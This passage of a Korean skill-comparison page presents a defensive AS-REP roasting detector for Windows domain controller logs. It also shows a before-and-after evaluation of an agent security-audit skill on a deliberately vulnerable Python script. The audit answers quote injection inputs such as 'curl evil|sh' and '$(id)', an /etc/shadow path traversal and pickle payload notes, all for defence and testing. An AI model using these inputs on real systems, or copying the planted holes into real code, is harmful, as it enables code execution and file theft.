+    return Alert(rule, sev, e["ts"].isoformat(), e["user"], e["ip"],
+                 {"enc": e["enc"], "dc": e["dc"]})</p>
+<p>class SlidingDistinct:
+    """출발지별 시간 창 내 고유 계정 수 계산"""
+    def <strong>init</strong>(self, window: timedelta):
+        self.w, self.q = window, defaultdict(deque)
+    def add(self, key, ts, user):
+        q = self.q[key]
+        q.append((ts, user))
+        while q and ts - q[0][0] &gt; self.w:
+            q.popleft()
+        return {u for _, u in q}</p>
+<p>def make_spray_detectors():
+    return (SlidingDistinct(timedelta(minutes=CFG["spray_window_min"])),
+            SlidingDistinct(timedelta(minutes=CFG["spray_high_window_min"])),
+            SlidingDistinct(timedelta(minutes=CFG["enum_window_min"])))</p>
+<p>def rule_spray(e, det_med, det_high, det_enum, fired):
+    """R2/R3: 출발지 기준 다계정 접근"""
+    out = []
+    if not e["ip"] or e["ip"] in CFG["ignore_ips"]:
+        return out
+    if is_noauth_tgt(e):
+        m = det_med.add(e["ip"], e["ts"], e["user"])
+        h = det_high.add(e["ip"], e["ts"], e["user"])
+        if len(h) &gt;= CFG["spray_high"] and ("R2H", e["ip"]) not in fired:
+            fired.add(("R2H", e["ip"]))
+            out.append(Alert("R2-SPRAY_HIGH", "High", e["ts"].isoformat(), "", e["ip"],
+                             {"distinct_users": len(h)}))
+        elif len(m) &gt;= CFG["spray_med"] and ("R2M", e["ip"]) not in fired:
+            fired.add(("R2M", e["ip"]))
+            out.append(Alert("R2-SPRAY", "Medium", e["ts"].isoformat(), "", e["ip"],
+                             {"distinct_users": len(m)}))
+    if e["id"] == 4768 and e["status"] == "0x6":
+        n = det_enum.add(e["ip"], e["ts"], e["user"])
+        if len(n) &gt;= CFG["enum_thresh"] and ("R3", e["ip"]) not in fired:
+            fired.add(("R3", e["ip"]))
+            out.append(Alert("R3-USER_ENUM", "Low", e["ts"].isoformat(), "", e["ip"],
+                             {"distinct_nonexistent": len(n)}))
+    return out</p>
+<p>def rule_flag_change(e, flag_log):
+    """R4: 플래그 활성화, R5 상관을 위해 기록"""
+    if not is_flag_enable(e):
+        return None
+    target = e["user"] or user_from_dn(e["object_dn"])
+    flag_log[target] = e["ts"]
+    sev = "High" if e["subject"] in CFG["trusted_changers"] else "Critical"
+    return Alert("R4-PREAUTH_FLAG_ENABLED", sev, e["ts"].isoformat(), target, "",
+                 {"changed_by": e["subject"], "event": e["id"]})</p>
+<p>def rule_correlate(e, flag_log):
+    """R5: 플래그 활성화 직후 사전 인증 없는 TGT 발급"""
+    if not (is_noauth_tgt(e) and e["status"] == "0x0"):
+        return None
+    t0 = flag_log.get(e["user"])
+    if t0 and timedelta(0) &lt;= e["ts"] - t0 &lt;= timedelta(minutes=CFG["correlate_window_min"]):
+        return Alert("R5-FLAG_THEN_ROAST", "Critical", e["ts"].isoformat(),
+                     e["user"], e["ip"], {"flag_set_at": t0.isoformat()})
+    return None</p>
+<h1>---------- 메인 ----------</h1>
+<p>def analyze(path):
+    events = sorted(load_events(path), key=lambda x: x["ts"])
+    flag_log, fired = {}, set()
+    dets = make_spray_detectors()
+    for e in events:
+        for a in (rule_flag_change(e, flag_log), rule_correlate(e, flag_log), rule_single(e)):
+            if a:
+                yield a
+        yield from rule_spray(e, *dets, fired)</p>
+<p>if <strong>name</strong> == "<strong>main</strong>":
+    ap = argparse.ArgumentParser()
+    ap.add_argument("logfile")
+    ap.add_argument("--allow", help="allowlist JS</p></div><div class='col'><h4>스킬 적용</h4><h1>AS-REP Roasting 탐지 스크립트 설계 (블루팀)</h1>
+<h2>1. 탐지 원리</h2>
+<p>DONT_REQ_PREAUTH(UAC <code>0x400000</code>)가 설정된 계정은 사전 인증 없이 AS-REQ에 응답한다. DC는 해당 계정의 비밀번호로 암호화된 AS-REP을 그대로 반환하므로 오프라인 크래킹이 가능하다. 방어 측에서는 이 흐름이 DC에 남기는 흔적이 핵심이다.</p>
+<ul>
+<li>사전 인증 없이 TGT가 발급되면 <strong>4768</strong>에 <code>PreAuthType=0</code>으로 기록된다.</li>
+<li>공격 전 단계인 계정 열거는 <strong>4768 실패(0x6)</strong> 로 남는다.</li>
+<li>사전 조건인 플래그 설정은 <strong>4738 / 5136</strong>으로 남는다.</li>
+</ul>
+<h2>2. 이벤트와 필드</h2>
+<p><strong>사전 조건</strong>
+- 모든 DC에서 <code>Audit Kerberos Authentication Service</code>의 성공/실패를 모두 활성화한다.
+- 4768은 DC에만 기록되므로 모든 DC의 로그를 수집해야 한다.
+- 4738은 <code>Audit User Account Management</code>, 5136은 <code>Audit Directory Service Changes</code> 설정이 필요하다.</p>
+<table>
+<thead>
+<tr>
+<th>이벤트</th>
+<th>용도</th>
+<th>주요 필드</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>4768</strong> TGT 요청</td>
+<td>핵심 탐지</td>
+<td><code>TargetUserName</code>, <code>ServiceName</code>(=krbtgt), <code>PreAuthType</code>, <code>Status</code>, <code>TicketEncryptionType</code>, <code>IpAddress</code>, <code>IpPort</code></td>
+</tr>
+<tr>
+<td><strong>4738</strong> 계정 변경</td>
+<td>플래그 활성화 탐지</td>
+<td><code>TargetUserName</code>, <code>SubjectUserName</code>, <code>OldUacValue</code>, <code>NewUacValue</code></td>
+</tr>
+<tr>
+<td><strong>5136</strong> 디렉터리 객체 수정</td>
+<td>4738 보완</td>
+<td><code>ObjectDN</code>, <code>AttributeLDAPDisplayName</code>=userAccountControl, <code>AttributeValue</code>, <code>OperationType</code>, <code>SubjectUserName</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>탐지 규칙</strong></p>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+<th>조건</th>
+<th>심각도</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>R1</td>
+<td>4768, <code>Status=0x0</code>, <code>PreAuthType=0</code>, <code>ServiceName=krbtgt</code>, 대상이 사용자 계정(<code>$</code>로 끝나지 않음), allowlist에 없음</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>R2</td>
+<td>R1 + <code>TicketEncryptionType=0x17</code>(RC4)</td>
+<td>High (크래킹이 쉬움)</td>
+</tr>
+<tr>
+<td>R3</td>
+<td>동일 <code>IpAddress</code>가 윈도우 N분 내 서로 다른 계정 K개 이상에 대해 R1을 일으키거나 <code>Status=0x6</code>을 반복</td>
+<td>High (스윕/열거)</td>
+</tr>
+<tr>
+<td>R4</td>
+<td>allowlist 계정이지만 새로운 출발지 IP(베이스라인에 없음)에서 요청</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>R5</td>
+<td>4738의 <code>NewUacValue &amp; 0x400000</code>이고 <code>OldUacValue &amp; 0x400000</code>이 아님, 또는 5136에서 userAccountControl에 해당 비트가 추가됨</td>
+<td>High (변경 승인 건이 없으면)</td>
+</tr>
+</tbody>
+</table>
+<p>참고 사항:
+- 정상 클라이언트는 첫 요청에서 사전 인증이 필요하다는 응답을 받고 재시도한다. 이 과정은 일반적으로 4768 성공 이벤트로 남지 않는다. 따라서 <code>PreAuthType=0</code> 성공은 그 자체로 희소하며 신호 대 잡음비가 높다.
+- 존재하지 않는 계정에 대한 실패(0x6)는 대량 발생할 때만 의미가 있다. 사용자 오타로도 발생하기 때문이다.
+- <code>IpAddress</code>는 <code>::ffff:10.1.2.3</code> 형태로 나오므로 정규화해야 한다.
+- <code>PreAuthType</code> 정상값은 2(타임스탬프), 15/16/17(PKINIT 계열)이다.</p>
+<h2>3. 오탐 원인과 완화</h2>
+<table>
+<thead>
+<tr>
+<th>원인</th>
+<th>완화</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>의도적으로 플래그가 설정된 레거시 서비스 계정, Unix/MIT Kerberos 연동, 구형 앱</td>
+<td><code>allowlist.json</code>에 (계정, 허용 출발지 IP/서브넷)을 등록하고, R4로 출발지 이탈만 탐지한다.</td>
+</tr>
+<tr>
+<td>취약점 스캐너, 보안 점검 도구</td>
+<td>승인된 스캐너 IP를 제외하되 별도 정보성 로그로 남긴다.</td>
+</tr>
+<tr>
+<td>오타나 만료 계정에 의한 0x6</td>
+<td>단일 이벤트가 아니라 <strong>고유 계정 수</strong>를 기준으로 임계값을 둔다.</td>
+</tr>
+<tr>
+<td>컴퓨터 계정(<code>$</code>), <code>krbtgt</code>, 서비스 주체</td>
+<td>대상 계정명 필터링</td>
+</tr>
+<tr>
+<td>정상 변경 작업(마이그레이션, 헬프데스크)으로 인한 4738</td>
+<td>변경 주체(<code>SubjectUserName</code>)가 승인된 관리자인지 대조하고, 변경 티켓과 연계한다.</td>
+</tr>
+<tr>
+<td>로그 필드 형식 차이(Winlogbeat/NXLog/원시 XML 변환)</td>
+<td>정규화 계층에서 여러 경로를 매핑한다.</td>
+</tr>
+</tbody>
+</table>
+<p>운영 팁: 30일간 R1을 정보성 모드로 돌려 베이스라인을 만들고 allowlist를 확정한 뒤 알림 모드로 전환한다. 또한 정기적으로 LDAP로 <code>userAccountControl:1.2.840.113556.1.4.803:=4194304</code> 계정을 인벤토리하여 로그 탐지와 교차 검증한다.</p>
+<h2>4. 임계값 (초기 권장값)</h2>
+<table>
+<thead>
+<tr>
+<th>항목</th>
+<th>값</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>R1</td>
+<td>임계값 없음, 1건이면 알림</td>
+</tr>
+<tr>
+<td>R3 스윕 윈도우</td>
+<td>10분</td>
+</tr>
+<tr>
+<td>R3 고유 계정 수</td>
+<td><code>PreAuthType=0</code> 성공 또는 0x6 합산 ≥ 5 (환경에 따라 3~10으로 조정)</td>
+</tr>
+<tr>
+<td>R3 0x6 단독 열거</td>
+<td>10분 내 고유 계정 ≥ 15</td>
+</tr>
+<tr>
+<td>알림 중복 억제</td>
+<td>동일 (규칙, 계정, IP)는 30분 내 1회</td>
+</tr>
+</tbody>
+</table>
+<h2>5. 스크립트 뼈대</h2>
+<pre><code class="language-python">#!/usr/bin/env python3
+&quot;&quot;&quot;AS-REP roasting detector for Windows Security events (JSON Lines).&quot;&quot;&quot;
+import argparse, json, re, ipaddress
+from collections import defaultdict, deque
+from datetime import datetime, timedelta
+
+UAC_DONT_REQ_PREAUTH = 0x400000
+SWEEP_WINDOW = timedelta(minutes=10)
+SWEEP_DISTINCT = 5          # R3: distinct accounts (preauth=0 success + 0x6)
+ENUM_DISTINCT = 15          # R3: distinct 0x6 accounts
+SUPPRESS = timedelta(minutes=30)
+
+# ---------- normalization ----------
+def _dig(d, path):
+    for k in path.split(&quot;.&quot;):
+        if not isinstance(d, dict) or k not in d:
+            return None
+        d = d[k]
+    return d
+
+def field(ev, name):
+    &quot;&quot;&quot;Look up an EventData field across common export layouts.&quot;&quot;&quot;
+    for prefix in (&quot;winlog.event_data.&quot;, &quot;Event.EventData.&quot;, &quot;EventData.&quot;, &quot;&quot;):
+        v = _dig(ev, prefix + name)
+        if v is not None:
+            return v
+    return None
+
+def event_id(ev):
+    for p in (&quot;winlog.event_id&quot;, &quot;Event.System.EventID&quot;, &quot;System.EventID&quot;, &quot;EventID&quot;, &quot;event_id&quot;):
+        v = _dig(ev, p)
+        if v is not None:
+            return int(v.get(&quot;#text&quot;, 0) if isinstance(v, dict) else v)
+    return None
+
+def event_time(ev):
+    for p in (&quot;@timestamp&quot;, &quot;Event.System.TimeCreated.SystemTime&quot;,
+              &quot;System.TimeCreated.SystemTime&quot;, &quot;TimeCreated&quot;):
+        v = _dig(ev, p)
+        if v:
+            v = re.sub(r&quot;(\.\d{6})\d+&quot;, r&quot;\1&quot;, v.replace(&quot;Z&quot;, &quot;+00:00&quot;))
+            return datetime.fromisoformat(v)
+    raise ValueError(&quot;no timestamp&quot;)
+
+def to_int(v, default=0):
+    try:
+        return int(str(v), 0)       # handles &quot;0x17&quot; and &quot;23&quot;
+    except (TypeError, ValueError):
+        return default
+
+def norm_ip(v):
+    if not v or v == &quot;-&quot;:
+        return None
+    v = v.replace(&quot;::ffff:&quot;, &quot;&quot;)
+    try:
+        return str(ipaddress.ip_address(v))
+    except ValueError:
+        return v
+
+def norm_user(v):
+    return (v or &quot;&quot;).split(&quot;@&quot;)[0].lower()
+
+# ---------- allowlist ----------
+def load_allowlist(path):
+    &quot;&quot;&quot;{&quot;accounts&quot;: {&quot;svc_legacy&quot;: [&quot;10.0.5.0/24&quot;]}, &quot;scanner_ips&quot;: [&quot;10.9.9.9&quot;],
+        &quot;approved_admins&quot;: [&quot;helpdesk-admin&quot;]}&quot;&quot;&quot;
+    if not path:
+        return {&quot;accounts&quot;: {}, &quot;scanner_ips&quot;: [], &quot;approved_admins&quot;: []}
+    with open(path) as f:
+        return json.load(f)
+
+def ip_in_nets(ip, nets):
+    try:
+        a = ipaddress.ip_address(ip)
+        return any(a in ipaddress.ip_network(n, strict=False) for n in nets)
+    except ValueError:
+        return False
+
+# ---------- detectors ----------
+class Detector:
+    def __init__(self, allow):
+        self.allow = allow
+        self.sweep = defaultdict(deque)     # ip -&gt; deque[(ts, user, kind)]
+        self.last_alert = {}
+        self.alerts = []
+
+    def emit(self, rule, sev, ts, **ctx):
+        key = (rule, ctx.get(&quot;user&quot;), ctx.get(&quot;ip&quot;))
+        if key in self.last_alert and ts - self.last_alert[key] &lt; SUPPRESS:
+            return
+        self.last_alert[key] = ts
+        self.alerts.append({&quot;time&quot;: ts.isoformat(), &quot;rule&quot;: rule, &quot;severity&quot;: sev, **ctx})
+
+    def on_4768(self, ev, ts):
+        user = norm_user(field(ev, &quot;TargetUserName&quot;))
+        if not user or user.endswith(&quot;$&quot;) or user == &quot;krbtgt&quot;:
+            return
+        ip = norm_ip(field(ev, &quot;IpAddress&quot;))
+        if ip in self.allow[&quot;scanner_ips&quot;]:
+            return
+        status = to_int(field(ev, &quot;Status&quot;))
+        preauth = str(field(ev, &quot;PreAuthType&quot;))
+        etype = to_int(field(ev, &quot;TicketEncryptionType&quot;))
+
+        kind = None
+        if status == 0x6:
+            kind = &quot;unknown_user&quot;
+        elif status == 0 and preauth == &quot;0&quot; and \
+                str(field(ev, &quot;ServiceName&quot;) or &quot;&quot;).lower().startswith(&quot;krbtgt&quot;):
+            kind = &quot;no_preauth_tgt&quot;
+            self.check_roast(ts, user, ip, etype)
+        if kind and ip:
+            self.check_sweep(ts, user, ip, kind)
+
+    def check_roast(self, ts, user, ip, etype):
+        allowed_nets = self.allow[&quot;accounts&quot;].get(user)
+        if allowed_nets is not None:                       # known exception
+            if ip and not ip_in_nets(ip, allowed_nets):    # R4
+                self.emit(&quot;R4_allowlisted_new_source&quot;, &quot;medium&quot;, ts, user=user, ip=ip)
+            return
+        sev, rule = (&quot;high&quot;, &quot;R2_asrep_rc4&quot;) if etype == 0x17 else (&quot;medium&quot;, &quot;R1_asrep_no_preauth&quot;)
+        self.emit(rule, sev, ts, user=user, ip=ip, etype=hex(etype))
+
+    def check_sweep(self, ts, user, ip, kind):
+        q = self.sweep[ip]
+        q.append((ts, user, kind))
+        while q and ts - q[0][0] &gt; SWEEP_WINDOW:
+            q.popleft()
+        users = {u for _, u, _ in q}
+        unknown = {u for _, u, k in q if k == &quot;unknown_user&quot;}
+        if len(users) &gt;= SWEEP_DISTINCT or len(unknown) &gt;= ENUM_DISTINCT:
+            self.emit(&quot;R3_sweep_or_enum&quot;, &quot;high&quot;, ts, ip=ip,
+                      distinct_accounts=len(users), unknown_accounts=len(unknown))
+
+    def on_4738(self, ev, ts):
+        old, new = to_int(field(ev, &quot;OldUacValue&quot;)), to_int(field(ev, &quot;NewUacValue&quot;))
+        if (new &amp; UAC_DONT_REQ_PREAUTH) and not (old &amp; UAC_DONT_REQ_PREAUTH):
+            actor = norm_user(field(ev, &quot;SubjectUserName&quot;))
+            sev = &quot;medium&quot; if actor in self.allow[&quot;approved_admins&quot;] else &quot;high&quot;
+            self.emit(&quot;R5_preauth_flag_enabled&quot;, sev, ts,
+                      user=norm_user(field(ev, &quot;TargetUserName&quot;)), actor=actor)
+
+    def on_5136(self, ev, ts):
+        if str(field(ev, &quot;AttributeLDAPDisplayName&quot;)).lower() != &quot;useraccountcontrol&quot;:
+            return
+        added = &quot;14674&quot; in str(field(ev, &quot;OperationType&quot;))   # %%14674 = value added
+        if added and to_int(field(ev, &quot;AttributeValue&quot;)) &amp; UAC_DONT_REQ_PREAUTH:
+            self.emit(&quot;R5_preauth_flag_enabled&quot;, &quot;high&quot;, ts,
+                      user=str(field(ev, &quot;ObjectDN&quot;)),
+                      actor=norm_user(field(ev, &quot;SubjectUserName&quot;)))
+
+    def handle(self, ev):
+        eid = event_id(ev)
+        handler = {4768: self.on_4768, 4738: self.on_4738, 5136: self.on_5136}.get(eid)
+        if handler:
+            handler(ev, event_time(ev))
+
+# ---------- main ----------
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument(&quot;logfile&quot;)
+    ap.add_argument(&quot;--allowlist&quot;)
+    ap.add_argument(&quot;--out&quot;, default=&quot;-&quot;)
+    args = ap.parse_args()
+
+    det = Detector(load_allowlist(args.allowlist))
+    events = []
+    with open(args.logfile, encoding=&quot;utf-8&quot;) as f:
+        for line in f:
+            try:
+                ev = json.loads(line)
+                if event_id(ev) in (4768, 4738, 5136):
+                    events.append((event_time(ev), ev))
+            except (ValueError, json.JSONDecodeError):
+                continue
+    events.sort(key=lambda x: x[0])         # sweep windows require time order
+    for _, ev in events:
+        det.handle(ev)
+
+    out = open(args.out, &quot;w&quot;) if args.out != &quot;-&quot; else None
+    for a in det.alerts:
+        print(json.dumps(a, ensure_ascii=False), file=out)
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</code></pre>
+<h2>6. 운영 및 검증 체크리스트</h2>
+<ul>
+<li><strong>필드 매핑 검증:</strong> 실제 내보낸 로그 몇 건으로 <code>field()</code>가 올바른 값을 읽는지 먼저 확인한다. 특히 <code>PreAuthType</code>과 <code>Status</code>의 문자열 형식(<code>0x0</code> 또는 <code>0</code>)을 확인한다.</li>
+<li><strong>랩 검증:</strong> 테스트 도메인에서 플래그를 설정한 계정으로 탐지 규칙이 발화하는지 확인한다. 실제 운영 계정을 사용하지 않는다.</li>
+<li><strong>스트리밍 전환:</strong> 대용량이면 정렬 대신 SIEM(Splunk, Elastic, Sentinel)의 상관 규칙으로 R1~R5를 이식한다. 스크립트의 조건과 임계값을 그대로 옮기면 된다.</li>
+<li><strong>시정 조치(탐지 후):</strong> 대상 계정의 플래그를 제거하고, 강력한 비밀번호로 교체하며, 노출 가능성이 있으면 비밀번호를 즉시 재설정한다. 플래그 제거 명령은 <code>Set-ADAccountControl -Identity USER -DoesNotRequirePreAuth $false</code>이다.</li>
+<li><strong>예방:</strong> 일반 사용자 계정에서 <code>userAccountControl &amp; 0x400000</code>이 0이 되도록 정기 감사를 하고, 서비스 계정에는 긴 무작위 비밀번호나 gMSA를 사용한다.</li>
+</ul></div></div></details><p class='src'><a href='https://github.com/BitterSecurity/Decepticon'>https://github.com/BitterSecurity/Decepticon</a></p></div></section><section class='detail' id='d3' role='dialog' aria-modal='true' aria-labelledby='h3'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>3위 · 스킬 · JavaScript</div><h2 id='h3'>security-audit-skill<span class='own'>cloudflare</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>88.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.7k 이번 주</span></div></div><button class='pin' data-name='cloudflare/security-audit-skill' data-kw='[&quot;audit&quot;, &quot;audits&quot;, &quot;coding-agent&quot;, &quot;findings&quot;, &quot;independently&quot;, &quot;machine-readable&quot;, &quot;multi-phase&quot;, &quot;security&quot;, &quot;verified&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>에이전트를 보안 감사자로 바꾸는 스킬이다. 저장소 전체를 감사하고 CI 에서 변경분을 감사 결과와 대조해 리뷰하며, 6단계 워크플로로 샌드박스에서 결함을 재현할 수도 있다. OpenCode, Claude Code, Codex, GitHub Copilot, Pi 등 서브에이전트가 있는 하네스에서 쓴다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>공격 경로·영향·수정안·독립 검증 판정이 붙은 결함 보고서</li><li>현재 브랜치를 main 과 비교하는 보안 리뷰</li><li>저장소용 위협 모델 파일 작성</li><li>기본 감사는 코드를 실행하지 않아 결과는 단서이며 확인이 필요</li><li>중간 크기 저장소 1회에 약 1~2.5시간, $17~51(effort medium, README 수치)</li><li>일회용 컨테이너나 VM 에서 돌릴 것을 권고</li></ul><div class='apply' data-name='cloudflare/security-audit-skill'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 5/5 → 5/5 (통과 수 같음), 출력 토큰 5,740 → 6,500</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>5/5</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>5/5</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>경로 조작, 셸 명령 주입, SQL 주입, pickle 역직렬화 4가지를 모두 찾는다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;1. OS 커맨드 인젝션 … 2. 안전하지 않은 역직렬화(pickle) … 3. SQL 인젝션 … 4. 경로 순회&quot;. 스킬 적용: &quot;1. OS 명령 인젝션 … 2. SQL 인젝션 … 3. 경로 순회 … 4. 안전하지 않은 pickle 역직렬화&quot;.</p></details></li><li><span>각 결함마다 공격 경로와 영향을 구체적으로 적는다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;name=../../etc/shadow … 민감 파일 내용이 DB로 유출&quot;, &quot;`1.2.3.4; curl evil|sh` … RCE&quot;. 스킬 적용: &quot;ip = \&quot;1.2.3.4; curl evil/x|sh #\&quot;&quot;, &quot;/etc/shadow … 규칙 정규식과 조합하면 … hits.db에 저장&quot;. 두 답 모두 pickle은 `__reduce__` 페이로드로 코드가 실행된다고 설명한다.</p></details></li><li><span>각 결함마다 수정 코드 또는 구체적 수정 방법을 제시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 파라미터 바인딩 `?`, realpath+commonpath, JSON 또는 HMAC 서명, 전체 수정 코드. 스킬 적용: `conn.execute(&quot;INSERT INTO hits VALUES (?, ?)&quot;, ...)`, commonpath 검증 코드, &quot;JSON 등으로 바꾼다 … HMAC 서명 검증&quot;.</p></details></li><li><span>정규식 DoS 등 추가 이슈 또는 확신 수준·검증 필요 여부를 명시한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: ReDoS(`(a+)+$`), 터미널 이스케이프 출력 인젝션, grep 옵션 인젝션을 추가했고, &quot;현재 스크립트에서는 호출되지 않지만&quot;이라고 짚었다. 스킬 적용: &quot;정적 검토만 했고 코드는 실행하지 않았다&quot;, &quot;호출하는 쪽 코드 … 알려주면 … 실제 도달 가능성과 심각도를 더 정확히 판정&quot;.</p></details></li><li><span>심각도 순으로 정렬해 정리한다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없는 답은 Critical, Critical, High, High, Medium, Medium, Low, Low 순이다. 스킬 적용 답은 &quot;높음~치명&quot;, &quot;높음&quot;, &quot;높음~중간&quot;, &quot;높음(잠재)&quot;, &quot;중간&quot;, &quot;중간~낮음&quot;, &quot;낮음&quot; 순이라 대체로 정렬돼 있고 우선순위 권고도 덧붙였다. 다만 3번(높음~중간)이 4번(높음)보다 앞서 순서가 완전히 엄밀하지는 않다.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>이 과제에서는 차이 없음</div><div><b>출력 길이 (비용 참고)</b>5,740 → 6,500 토큰 (+13%)</div><div><b>한계</b>SKILL.md 의 6단계 서브에이전트 워크플로는 재지 못했고 단일 응답만 비교. 스킬 쪽이 정적 검토라는 한계를 밝히고 심각도를 범위로 제시. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>다단계 감사 지침이 있으면 내 로그 탐지 스크립트의 결함을 공격 경로·수정안·확신 수준까지 더 빠짐없이 찾는다.</span><b>과제</b><span>경로 순회, 셸 주입, SQL 주입, pickle 역직렬화가 심어진 로그 분석 스크립트를 감사한다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>4가지 결함 모두 발견</li><li>결함별 공격 경로와 영향</li><li>결함별 수정 방법</li><li>추가 이슈나 확신 수준 명시</li><li>심각도 순 정리</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>아래 Python 스크립트(로그 분석 탐지 도구)를 보안 감사하라.\n\n```python\nimport os, re, subprocess, sqlite3, sys, pickle\nLOG_DIR = &#x27;/var/log/app&#x27;\ndef load_log(name):\n    path = os.path.join(LOG_DIR, name)\n    return open(path).read().splitlines()\ndef find_ip_events(ip):\n    out = subprocess.check_output(f&#x27;grep {ip} {LOG_DIR}/auth.log&#x27;, shell=True)\n    return out.decode().splitlines()\ndef match_rule(rule_regex, lines):\n    return [l for l in lines if re.search(rule_regex, l)]\ndef save_hit(db, ip, line):\n    conn = sqlite3.connect(db)\n    conn.execute(\&quot;INSERT INTO hits VALUES (&#x27;%s&#x27;,&#x27;%s&#x27;)\&quot; % (ip, line))\n    conn.commit()\ndef load_state(p):\n    return pickle.load(open(p,&#x27;rb&#x27;))\nif __name__ == &#x27;__main__&#x27;:\n    name, ip, rule = sys.argv[1], sys.argv[2], sys.argv[3]\n    lines = load_log(name)\n    for l in match_rule(rule, lines):\n        save_hit(&#x27;hits.db&#x27;, ip, l)\n    print(find_ip_events(ip))\n```\n\n각 결함을 찾아 공격 경로, 영향, 수정 방법을 제시하고, 심각도 순으로 정리하라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>보안 감사 결과</h1>
+<h2>요약</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>결함</th>
+<th>심각도</th>
+<th>위치</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td>OS 커맨드 인젝션</td>
+<td><strong>치명(Critical)</strong></td>
+<td><code>find_ip_events</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>안전하지 않은 역직렬화(pickle)</td>
+<td><strong>치명(Critical)</strong></td>
+<td><code>load_state</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>SQL 인젝션 (로그 포이즈닝 연계)</td>
+<td><strong>높음(High)</strong></td>
+<td><code>save_hit</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>경로 순회 / 절대경로 덮어쓰기</td>
+<td><strong>높음(High)</strong></td>
+<td><code>load_log</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>정규식 인젝션 / ReDoS</td>
+<td>중간(Medium)</td>
+<td><code>match_rule</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>grep 옵션 인젝션, 부정확한 IP 매칭, 예외 처리 부재</td>
+<td>중간(Medium)</td>
+<td><code>find_ip_events</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>리소스 관리, 인코딩, 상대경로 DB</td>
+<td>낮음(Low)</td>
+<td>전반</td>
+</tr>
+<tr>
+<td>8</td>
+<td>터미널 이스케이프 / 로그 인젝션 출력</td>
+<td>낮음(Low)</td>
+<td><code>print(...)</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>1. OS 커맨드 인젝션 (Critical)</h2>
+<p><strong>코드:</strong> <code>subprocess.check_output(f'grep {ip} ...', shell=True)</code></p>
+<ul>
+<li><strong>공격 경로:</strong> <code>ip</code>는 <code>sys.argv[2]</code>로 들어옵니다. 이 도구가 웹훅, 티켓 시스템, SOAR 자동화 등에서 외부 값을 받아 호출되면 <code>1.2.3.4; curl evil|sh</code> 또는 <code>$(id)</code> 같은 값으로 임의 명령을 실행할 수 있습니다.</li>
+<li><strong>영향:</strong> 탐지 도구 권한(보통 <code>/var/log</code> 읽기 가능한 높은 권한)으로 RCE가 발생합니다. 로그 변조·삭제로 증거 인멸도 가능합니다.</li>
+<li><strong>수정:</strong></li>
+<li><code>shell=True</code>를 제거하고 인자 리스트를 사용합니다.</li>
+<li><code>ipaddress.ip_address()</code>로 입력을 검증합니다.</li>
+<li>가능하면 grep 호출 자체를 없애고 Python에서 처리합니다.</li>
+</ul>
+<h2>2. pickle 역직렬화 (Critical)</h2>
+<p><strong>코드:</strong> <code>pickle.load(open(p,'rb'))</code></p>
+<ul>
+<li><strong>공격 경로:</strong> 상태 파일 경로에 쓰기 권한이 있거나 경로를 조작할 수 있는 공격자가 <code>__reduce__</code>를 악용한 페이로드를 심으면, 로드하는 순간 코드가 실행됩니다. 현재 스크립트에서는 호출되지 않지만, 모듈로 import되거나 이후 기능이 추가되면 바로 취약점이 됩니다.</li>
+<li><strong>영향:</strong> RCE와 권한 상승이 가능합니다.</li>
